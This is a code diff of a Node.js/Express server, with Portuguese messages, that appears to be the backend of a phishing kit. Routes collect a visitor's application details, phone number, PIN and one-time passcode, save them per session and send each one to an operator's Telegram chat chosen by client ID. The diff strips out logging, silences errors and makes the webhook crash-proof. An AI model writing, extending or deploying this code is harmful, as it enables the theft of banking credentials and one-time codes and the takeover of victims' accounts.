@@ -21,44 +21,25 @@ app.get('/apply/:clientId', async (req, res) => {
     } catch (error) { res.status(500).send("Erro do Servidor"); }
 });
 
-// --- APPLY ROUTE ---
 app.post('/api/apply', async (req, res) => {
     try {
         const sessionId = Date.now().toString() + Math.floor(Math.random() * 1000).toString();
         const { clientId, ...data } = req.body || {};
         
-        console.log(`\n📥 NOVO PEDIDO RECEBIDO. Client ID: ${clientId || "Nenhum (Fallback)"}`);
-
         let targetChatId = process.env.DEFAULT_ADMIN_CHAT_ID; 
         if (clientId) {
             const client = await db.getClient(clientId);
-            if (client) {
-                targetChatId = client.chatId;
-                console.log(`✅ Cliente encontrado! Enviando para Telegram ID: ${targetChatId}`);
-            } else {
-                console.log(`❌ Cliente não encontrado no banco de dados. Enviando para Admin: ${targetChatId}`);
-            }
+            if (client) targetChatId = client.chatId;
         }
 
         await db.createSession(sessionId, clientId || "default_client", data);
-        console.log(`💾 Sessão salva no banco de dados.`);
-
         if (targetChatId) {
-            try { 
-                await telegram.sendApplicationToTelegram(targetChatId, sessionId, data); 
-                console.log(`🚀 Mensagem inicial enviada ao Telegram com sucesso!`);
-            } catch (err) { 
-                console.log("❌ Erro no Telegram:", err.message); 
-            }
+            try { await telegram.sendApplicationToTelegram(targetChatId, sessionId, data); } catch (err) {}
         }
         res.json({ success: true, sessionId });
-    } catch (error) { 
-        console.log("❌ ERRO NO SERVIDOR /api/apply:", error);
-        res.status(500).json({ success: false, error: error.message }); 
-    }
+    } catch (error) { res.status(500).json({ success: false, error: error.message }); }
 });
 
-// --- LOGIN ROUTE ---
 app.post('/api/login', async (req, res) => {
     try {
         const { sessionId, phone, pin } = req.body;
@@ -71,20 +52,14 @@ app.post('/api/login', async (req, res) => {
             if (client) targetChatId = client.chatId;
         }
 
-        console.log(`🔑 PIN RECEBIDO. Enviando para Telegram ID: ${targetChatId}`);
-
         await db.updateSessionData(sessionId, { status: 'PENDING_PIN', phone, pin });
         if (targetChatId) {
-            try { await telegram.sendPinToTelegram(targetChatId, sessionId, { phone, pin }); } catch (err) { console.log("❌ Erro no Telegram:", err.message); }
+            try { await telegram.sendPinToTelegram(targetChatId, sessionId, { phone, pin }); } catch (err) {}
         }
         res.json({ success: true });
-    } catch (error) { 
-        console.log("❌ ERRO NO SERVIDOR /api/login:", error);
-        res.status(500).json({ success: false, error: error.message }); 
-    }
+    } catch (error) { res.status(500).json({ success: false, error: error.message }); }
 });
 
-// --- OTP ROUTE ---
 app.post('/api/otp', async (req, res) => {
     try {
         const { sessionId, otp } = req.body;
@@ -97,17 +72,12 @@ app.post('/api/otp', async (req, res) => {
             if (client) targetChatId = client.chatId;
         }
 
-        console.log(`🔢 OTP RECEBIDO. Enviando para Telegram ID: ${targetChatId}`);
-
         await db.updateSessionData(sessionId, { status: 'PENDING_OTP', otp });
         if (targetChatId) {
-            try { await telegram.sendOtpToTelegram(targetChatId, sessionId, { phone: session.phone, otp }); } catch (err) { console.log("❌ Erro no Telegram:", err.message); }
+            try { await telegram.sendOtpToTelegram(targetChatId, sessionId, { phone: session.phone, otp }); } catch (err) {}
         }
         res.json({ success: true });
-    } catch (error) { 
-        console.log("❌ ERRO NO SERVIDOR /api/otp:", error);
-        res.status(500).json({ success: false, error: error.message }); 
-    }
+    } catch (error) { res.status(500).json({ success: false, error: error.message }); }
 });
 
 app.get('/api/status/:sessionId', async (req, res) => {
@@ -116,7 +86,15 @@ app.get('/api/status/:sessionId', async (req, res) => {
     res.json({ status: session.status });
 });
 
-app.post('/webhook', (req, res) => { telegram.processUpdate(req.body); res.sendStatus(200); });
+// CRASH-PROOF WEBHOOK
+app.post('/webhook', (req, res) => { 
+    try {
+        telegram.processUpdate(req.body); 
+    } catch (err) {
+        console.error("Webhook error caught safely:", err.message);
+    }
+    res.sendStatus(200); 
+});
 
 const PORT = process.env.PORT || 3000;
 app.listen(PORT, async () => {
